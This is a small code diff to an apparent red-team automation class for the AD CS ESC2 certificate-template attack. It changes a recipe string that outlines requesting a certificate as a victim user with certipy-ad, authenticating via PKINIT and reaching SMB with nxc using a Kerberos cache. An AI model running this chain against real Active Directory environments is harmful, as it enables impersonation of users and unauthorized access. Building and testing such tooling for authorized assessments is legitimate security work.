@@ -14,4 +14,4 @@ class ADCSESC2Executor(ADCSRequestExecutor):
     template_default = "ESC2"
     template_description = "Any-Purpose / no-EKU certificate template to request."
     recipe_ref = ("UNVERIFIED ADCS-ESC2: certipy-ad req -template <ESC2> -upn <victim> "
-                  "-> auth (PKINIT) -> nxc smb -k; verified key-material destruction")
+                  "-> auth (PKINIT) -> nxc smb --use-kcache; verified key-material destruction")
